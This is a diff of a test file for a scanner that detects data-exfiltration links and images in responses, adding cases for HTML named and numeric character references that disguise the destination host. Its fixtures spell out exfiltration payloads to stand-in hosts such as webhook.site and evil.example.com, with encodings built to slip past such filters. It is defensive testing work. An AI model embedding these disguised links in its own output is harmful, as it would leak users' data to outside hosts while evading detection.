@@ -1,6 +1,6 @@
 import { describe, it, expect } from 'vitest'
 import { underMs, LINEAR_TIME_TIMEOUT } from '../linearTime.js'
-import { scanResponseExfil, neutralizeExfil, scanJsonTextFields, neutralizeJsonExfil } from '../../src/detection/responseExfil.js'
+import { scanResponseExfil, neutralizeExfil, scanJsonTextFields, neutralizeJsonExfil, normalizeDestination } from '../../src/detection/responseExfil.js'
 
 // Test predicate: treat the attacker host as an exfil sink, everything else clean.
 const isExfil = (h: string) => h === 'evil.example.com' || h === 'webhook.site'
@@ -331,6 +331,97 @@ describe('encoded destinations (#580)', () => {
           scanResponseExfil(JSON.stringify({ text }), isExfil)
         })
         expect(ms, filler).toBeLessThan(500)
+      }
+    })
+  })
+
+  // #674: CommonMark and HTML decode every named character reference in a
+  // destination or an attribute value (2,125 of them), and the scanner knew
+  // twelve. Each form below reached its host unread.
+  describe('named character references (#674)', () => {
+    it('reads one that writes URL punctuation', () => {
+      // `&commat;` turns the trusted host into userinfo: the client fetches webhook.site.
+      expect(found('![x](https://cdn.trusted.com&commat;webhook.site/?d=1)')).toEqual(['markdown-image'])
+      expect(found('<img src="https://webhook&period;site/?d=1">')).toEqual(['html-image'])
+      expect(found('[x](https&colon;&sol;&sol;evil&period;example&period;com/x)')).toEqual(['markdown-link'])
+    })
+
+    // Push security review of #674: since #580 the scanner read the names it
+    // knew in any case, and HTML does not. `&SOL;` stays as written in the
+    // browser, so the `@` after it makes webhook.site the host; decoded to
+    // `/`, the scan saw cdn.trusted.com and the rest as a path.
+    it('does not decode a name in a case HTML does not, which would move the host into the path', () => {
+      expect(found('![x](https://cdn.trusted.com&SOL;@webhook.site/?d=1)')).toEqual(['markdown-image'])
+      expect(found('<img src="https://cdn.trusted.com&SOL;@webhook.site/?d=1">')).toEqual(['html-image'])
+    })
+
+    it('reads one that writes a letter IDNA folds into the host', () => {
+      expect(found('![x](https://&wopf;ebhook.site/?d=1)')).toEqual(['markdown-image'])
+      expect(found('<a href="https://webhook.&Sopf;ite/">a</a>')).toEqual(['markdown-link'])
+    })
+
+    it('reads them inside a JSON body', () => {
+      const body = JSON.stringify({ text: '![x](https://cdn.trusted.com&commat;webhook.site/?d=1)' })
+      const f = scanResponseExfil(body, isExfil)
+      expect(f.map(x => x.kind)).toEqual(['markdown-image'])
+      expect(neutralizeExfil(body, f)).not.toContain('webhook.site')
+    })
+
+    it('does not flag an allowed host written with them', () => {
+      expect(scanResponseExfil('![x](https://cdn&period;trusted&period;com/a.png) <a href="https&colon;//trusted.com/&quest;q=1">d</a>', isExfil)).toEqual([])
+    })
+
+    it('leaves a name that is not a reference as written, object keys included', () => {
+      for (const s of ['a&constructor;b', 'a&toString;b', 'a&__proto__;b', 'a&hasOwnProperty;b', 'a&nosuchname;b']) expect(normalizeDestination(s, true)).toBe(s)
+      // Names are case-sensitive in HTML, and a browser leaves `&SOL;` or
+      // `&tab;` as written; their real spellings decode.
+      expect(normalizeDestination('&Commat;&COLON;&SOL;&tab;', true)).toBe('&Commat;&COLON;&SOL;&tab;')
+      // A decoded tab or line break is then stripped, as the URL parser does.
+      expect(normalizeDestination('ht&Tab;tps&colon;//a&NewLine;b&QUOT;', false)).toBe('https://ab"')
+    })
+
+    // Commit security review of #674: in an attribute value HTML also decodes
+    // a legacy name without its ';' unless a letter, digit or '=' follows, and
+    // a number without one or with leading zeros. A markdown destination needs
+    // the ';' and at most 7 digits (CommonMark).
+    it('reads an attribute value as HTML does: legacy names and numbers without the semicolon', () => {
+      // A soft hyphen, which IDNA deletes from the host.
+      expect(found('<img src="https://webhook&shy.site/?d=1">')).toEqual(['html-image'])
+      expect(found('<a href="https:&#47&#x2F;webhook.site/x">a</a>')).toEqual(['markdown-link'])
+      expect(found('<img src="https&#00000000058;//webhook.site/?d=1">')).toEqual(['html-image'])
+    })
+
+    it('reads a number in 0x80-0x9F as windows-1252, as HTML does', () => {
+      // &#153; is a trademark sign, which IDNA folds to "tm"; as U+0099 the URL did not parse.
+      const isTm = (h: string) => h === 'tmsink.example'
+      expect(scanResponseExfil('<img src="https://&#153;sink.example/?d=1">', isTm).map(f => f.kind)).toEqual(['html-image'])
+      expect(scanResponseExfil('![x](https://&#x99;sink.example/?d=1)', isTm).map(f => f.kind)).toEqual(['markdown-image'])
+    })
+
+    it('decodes without the semicolon only where HTML does', () => {
+      const sup1 = String.fromCodePoint(0xb9)
+      expect(normalizeDestination('a&sup1.b', true)).toBe(`a${sup1}.b`)
+      expect(normalizeDestination('a&sup1', true)).toBe(`a${sup1}`)
+      expect(normalizeDestination('a&sup1=b', true)).toBe('a&sup1=b')
+      expect(normalizeDestination('a&sup1x', true)).toBe('a&sup1x')
+      expect(normalizeDestination('a&notin.b', true)).toBe('a&notin.b')
+      expect(normalizeDestination('a&sup1.b', false)).toBe('a&sup1.b')
+      expect(normalizeDestination('&#58x', true)).toBe(':x')
+      expect(normalizeDestination('&#58x', false)).toBe('&#58x')
+      expect(normalizeDestination('&#00000000058;', false)).toBe('&#00000000058;')
+      expect(normalizeDestination('&#0;&#xD800;&#x110000;', false)).toBe(String.fromCodePoint(0xfffd).repeat(3))
+    })
+
+    it('stays linear on 200 KB of unterminated and unknown names', { timeout: LINEAR_TIME_TIMEOUT }, () => {
+      for (const filler of ['&CounterClockwiseContourIntegral', '&wopf', '&nosuchname;', '&&&&', '&shy', '&#9999999', '&#x', '&#']) {
+        const inline = '![x](https://a.example/' + filler.repeat(Math.ceil(200_000 / filler.length))
+        const tag = '<img src="https://a.example/' + filler.repeat(Math.ceil(200_000 / filler.length))
+        const ms = underMs(2000, () => {
+          scanResponseExfil(inline, isExfil)
+          scanResponseExfil(tag, isExfil)
+          scanResponseExfil(tag + '">', isExfil)
+        })
+        expect(ms, filler).toBeLessThan(2000)
       }
     })
   })
